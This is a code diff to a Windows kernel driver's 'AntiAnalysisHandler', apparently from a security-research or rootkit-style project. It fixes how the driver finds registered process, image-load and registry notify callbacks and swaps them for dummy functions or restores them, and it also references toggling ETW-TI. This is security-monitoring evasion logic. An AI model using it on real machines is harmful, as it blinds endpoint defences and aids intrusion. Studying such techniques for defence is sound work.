@@ -175,7 +175,7 @@ NTSTATUS AntiAnalysisHandler::EnableDisableEtwTI(_In_ bool enable) {
 
 /*
 * Description:
-* RestoreObCallback is responsible to restoring a certain callback from the callback list.
+* RestoreCallback restores a disabled callback to its registered list.
 *
 * Parameters:
 * @callback [_In_ IoctlKernelCallback&] -- Callback to remove.
@@ -204,7 +204,7 @@ NTSTATUS AntiAnalysisHandler::RestoreCallback(_In_ IoctlKernelCallback& callback
 * RestoreObCallback is responsible to restoring a certain callback from the callback list.
 *
 * Parameters:
-* @callback [_Inout_ DisabledKernelCallback*] -- Callback to remove.
+* @callback [_Inout_ DisabledKernelCallback*] -- Callback to restore.
 *
 * Returns:
 * @status   [NTSTATUS]						  -- Whether successfuly restored or not.
@@ -267,12 +267,12 @@ NTSTATUS AntiAnalysisHandler::RestoreCallback(_Inout_ DisabledKernelCallback* ca
 			replacedFunction = reinterpret_cast<ULONG64>(LoadImageNotifyDummyFunction);
 			break;
 		}
-		status = ListAndReplacePsNotifyRoutines(nullptr, replacedFunction, callback->CallbackAddress);
+		status = ListAndReplacePsNotifyRoutines(&routines, callback->CallbackAddress, replacedFunction);
 	}
 	else if (callback->Type == CmRegistryType) {
 		IoctlCallbackList<CmCallback> callbacks{};
 		ULONG64 replacedFunction = reinterpret_cast<ULONG64>(RegistryCallbackDummyFunction);
-		status = ListAndReplaceRegistryCallbacks(nullptr, replacedFunction, callback->CallbackAddress);
+		status = ListAndReplaceRegistryCallbacks(nullptr, callback->CallbackAddress, replacedFunction);
 	}
 
 	if (NT_SUCCESS(status))
@@ -338,6 +338,7 @@ NTSTATUS AntiAnalysisHandler::ReplaceCallback(_In_ IoctlKernelCallback& callback
 	else if (callback.Type >= PsCreateProcessTypeEx && callback.Type <= PsImageLoadType) {
 		IoctlCallbackList<PsRoutine> routines{};
 		ULONG64 replacerFunction = 0;
+		routines.Type = callback.Type;
 
 		switch (callback.Type) {
 		case PsCreateProcessType:
@@ -355,7 +356,7 @@ NTSTATUS AntiAnalysisHandler::ReplaceCallback(_In_ IoctlKernelCallback& callback
 			break;
 		}
 
-		status = ListAndReplacePsNotifyRoutines(nullptr, replacerFunction, callback.CallbackAddress);
+		status = ListAndReplacePsNotifyRoutines(&routines, replacerFunction, callback.CallbackAddress);
 		callbackEntry.CallbackAddress = callback.CallbackAddress;
 		callbackEntry.Type = callback.Type;
 	}
@@ -590,7 +591,7 @@ NTSTATUS AntiAnalysisHandler::ListPsNotifyRoutines(_Inout_ IoctlCallbackList<PsR
 * ListPsNotifyRoutines is responsible to list all registered PsNotify routines.
 *
 * Parameters:
-* @callbacks		[_Inout_opt_ IoctlCallbackList<PsRoutine>*] -- All callbacks as list.
+* @callbacks		[_Inout_ IoctlCallbackList<PsRoutine>*] -- Callback type and optional listing output.
 * @replacerFunction [_In_opt_ ULONG64]							-- Function to replace with.
 * @replacedFunction [_In_opt_ ULONG64]							-- Function to be replaced.
 *
@@ -598,7 +599,7 @@ NTSTATUS AntiAnalysisHandler::ListPsNotifyRoutines(_Inout_ IoctlCallbackList<PsR
 * @status			[NTSTATUS]									-- Whether successfuly listed or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-NTSTATUS AntiAnalysisHandler::ListAndReplacePsNotifyRoutines(_Inout_opt_ IoctlCallbackList<PsRoutine>* callbacks,
+NTSTATUS AntiAnalysisHandler::ListAndReplacePsNotifyRoutines(_Inout_ IoctlCallbackList<PsRoutine>* callbacks,
 	_In_opt_ ULONG64 replacerFunction, 
 	_In_opt_ ULONG64 replacedFunction, _In_ KPROCESSOR_MODE outputMode) {
 	MemoryGuard guard;
@@ -616,7 +617,7 @@ NTSTATUS AntiAnalysisHandler::ListAndReplacePsNotifyRoutines(_Inout_opt_ IoctlCa
 	listSignature.Reversed = false;
 	listSignature.Wildcard = 0xCC;
 
-	if (!callbacks && (replacerFunction == 0 || replacedFunction == 0))
+	if (!callbacks || ((replacerFunction == 0) != (replacedFunction == 0)))
 		return STATUS_INVALID_PARAMETER;
 
 	switch (callbacks->Type) {
@@ -716,11 +717,11 @@ NTSTATUS AntiAnalysisHandler::ListAndReplacePsNotifyRoutines(_Inout_opt_ IoctlCa
 		return status;
 	}
 
-	if (callbacks && callbacks->Count != routinesCount) {
+	if (!replacedFunction && callbacks->Count != routinesCount) {
 		callbacks->Count = routinesCount;
 		return status;
 	}
-	if (callbacks && callbacks->Callbacks) {
+	if (!replacedFunction && callbacks->Callbacks) {
 		status = outputMode == UserMode ? ProbeAddress(callbacks->Callbacks,
 			routinesCount * sizeof(PsRoutine),
 			__alignof(PsRoutine*)) : STATUS_SUCCESS;
@@ -736,17 +737,19 @@ NTSTATUS AntiAnalysisHandler::ListAndReplacePsNotifyRoutines(_Inout_opt_ IoctlCa
 		}
 	}
 
+	bool replaced = false;
 	for (ULONG i = 0; i < routinesCount; i++) {
 		currentRoutineAddress = routinesList[i];
 		currentRoutineAddress &= ROUTINE_MASK;
 		currentRoutine = reinterpret_cast<PPS_ROUTINE>(currentRoutineAddress);
 
-		if (currentRoutine->RoutineAddress == replacedFunction) {
+		if (replacedFunction && currentRoutine->RoutineAddress == replacedFunction) {
 			currentRoutine->RoutineAddress = replacerFunction;
+			replaced = true;
 			break;
 		}
 
-		if (callbacks && callbacks->Callbacks) {
+		if (!replacedFunction && callbacks->Callbacks) {
 			callbacks->Callbacks[i].CallbackAddress = currentRoutine->RoutineAddress;
 
 			__try {
@@ -767,7 +770,7 @@ NTSTATUS AntiAnalysisHandler::ListAndReplacePsNotifyRoutines(_Inout_opt_ IoctlCa
 	}
 
 	callbacks->Count = routinesCount;
-	return status;
+	return replacedFunction && !replaced ? STATUS_NOT_FOUND : status;
 }
 
 /*
